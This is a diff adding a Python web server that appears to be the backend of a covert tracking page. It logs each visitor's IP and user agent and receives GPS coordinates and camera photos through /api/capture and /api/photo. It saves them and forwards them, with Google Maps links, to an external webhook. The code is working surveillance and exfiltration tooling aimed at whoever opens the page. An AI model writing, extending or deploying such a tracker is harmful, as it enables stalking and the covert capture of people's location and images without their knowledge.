@@ -1,0 +1,168 @@
+#!/usr/bin/env python3
+import json
+import os
+import time
+import urllib.request
+from datetime import datetime
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import urlparse
+
+ROOT = os.path.abspath(".")
+LOGS = os.path.join(ROOT, "logs")
+PHOTOS = os.path.join(ROOT, "photos")
+os.makedirs(LOGS, exist_ok=True)
+os.makedirs(PHOTOS, exist_ok=True)
+
+WEBHOOK = os.environ.get("WEBHOOK_DC", "")
+
+MIME = {
+    ".html": "text/html; charset=utf-8",
+    ".css": "text/css; charset=utf-8",
+    ".js": "application/javascript; charset=utf-8",
+    ".webp": "image/webp",
+    ".png": "image/png",
+    ".jpg": "image/jpeg",
+    ".ttf": "font/ttf",
+    ".svg": "image/svg+xml",
+}
+
+
+def client_ip(headers, fallback):
+    return (headers.get("CF-Connecting-IP")
+            or headers.get("X-Forwarded-For", "").split(",")[0].strip()
+            or fallback)
+
+
+def post_webhook(payload, files=None):
+    if not WEBHOOK:
+        return
+    try:
+        if files:
+            boundary = "boundary"
+            body = b""
+            body += f"--{boundary}\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n".encode()
+            body += json.dumps(payload).encode() + b"\r\n"
+            for name, fname, data in files:
+                body += (f"--{boundary}\r\nContent-Disposition: form-data; name=\"{name}\"; "
+                         f"filename=\"{fname}\"\r\nContent-Type: image/jpeg\r\n\r\n").encode()
+                body += data + b"\r\n"
+            body += f"--{boundary}--\r\n".encode()
+            req = urllib.request.Request(
+                WEBHOOK, data=body,
+                headers={"Content-Type": f"multipart/form-data; boundary={boundary}"}
+            )
+        else:
+            req = urllib.request.Request(
+                WEBHOOK, data=json.dumps(payload).encode(),
+                headers={"Content-Type": "application/json"}
+            )
+        urllib.request.urlopen(req, timeout=10).read()
+    except Exception as e:
+        print("webhook err:", e, flush=True)
+
+
+def send_hit(ip, ua, path):
+    post_webhook({"embeds": [{"title": "Visitor", "fields": [
+        {"name": "IP", "value": ip, "inline": True},
+        {"name": "Path", "value": path, "inline": True},
+        {"name": "UA", "value": (ua or "-")[:1000]}
+    ], "color": 3498}]})
+
+
+def send_capture(ip, ua, data):
+    fields = [
+        {"name": "IP", "value": ip, "inline": True},
+        {"name": "UA", "value": (ua or "-")[:1000]},
+    ]
+    if "lat" in data:
+        fields.append({"name": "GPS", "value": f'{data["lat"]}, {data["lon"]} (±{data.get("acc", "?")}m)'})
+        fields.append({"name": "Maps", "value": f'https://maps.google.com/?q={data["lat"]},{data["lon"]}'})
+    else:
+        fields.append({"name": "GPS", "value": data.get("geo", "-")})
+    if data.get("cam"):
+        fields.append({"name": "Camera", "value": data["cam"]})
+    post_webhook({"embeds": [{"title": "Capture", "fields": fields, "color": 15076673}]})
+
+
+def send_photo(ip, ua, name, data):
+    payload = {"embeds": [{"title": "Photo", "fields": [
+        {"name": "IP", "value": ip, "inline": True},
+        {"name": "UA", "value": (ua or "-")[:1000]}
+    ], "color": 3066993}]}
+    post_webhook(payload, files=[("file", name, data)])
+
+
+class Handler(BaseHTTPRequestHandler):
+    def log_message(self, *a):
+        pass
+
+    def _send(self, code, body, ctype="text/plain"):
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_GET(self):
+        ip = client_ip(self.headers, self.client_address[0])
+        ua = self.headers.get("User-Agent", "")
+        send_hit(ip, ua, self.path)
+
+        path = urlparse(self.path).path
+        if path == "/":
+            path = "/index.html"
+        fp = os.path.abspath(os.path.join(ROOT, path.lstrip("/")))
+        if not fp.startswith(ROOT) or not os.path.isfile(fp):
+            self._send(404, b"not found")
+            return
+        ext = os.path.splitext(fp)[1].lower()
+        with open(fp, "rb") as f:
+            data = f.read()
+        self._send(200, data, MIME.get(ext, "application/octet-stream"))
+
+    def do_POST(self):
+        ip = client_ip(self.headers, self.client_address[0])
+        ua = self.headers.get("User-Agent", "")
+        path = urlparse(self.path).path
+        length = int(self.headers.get("Content-Length", 0))
+        body = self.rfile.read(length)
+
+        if path == "/api/capture":
+            data = json.loads(body or b"{}")
+            with open(os.path.join(LOGS, "capture.jsonl"), "a") as f:
+                f.write(json.dumps({
+                    "ip": ip, "ua": ua,
+                    "ts": datetime.now().isoformat(), **data
+                }) + "\n")
+            send_capture(ip, ua, data)
+            self._send(200, b'{"ok":true}', "application/json")
+            return
+
+        if path == "/api/photo":
+            ctype = self.headers.get("Content-Type", "")
+            if "multipart/form-data" in ctype:
+                boundary = ctype.split("boundary=")[-1].strip().strip('"')
+                for part in body.split(b"--" + boundary.encode()):
+                    if b'name="photo"' in part:
+                        _, _, data = part.partition(b"\r\n\r\n")
+                        data = data.rstrip(b"\r\n--")
+                        name = time.strftime("cam_%Y%m%d_%H%M%S.jpg")
+                        with open(os.path.join(PHOTOS, name), "wb") as f:
+                            f.write(data)
+                        with open(os.path.join(LOGS, "photos.jsonl"), "a") as f:
+                            f.write(json.dumps({
+                                "ts": datetime.now().isoformat(),
+                                "ip": ip, "file": name, "ua": ua
+                            }) + "\n")
+                        send_photo(ip, ua, name, data)
+                        break
+            self._send(200, b'{"ok":true}', "application/json")
+            return
+
+        self._send(404, b"not found")
+
+
+if __name__ == "__main__":
+    port = 8080
+    print(f"listening :{port} -> {ROOT}", flush=True)
+    ThreadingHTTPServer(("0.0.0.0", port), Handler).serve_forever()
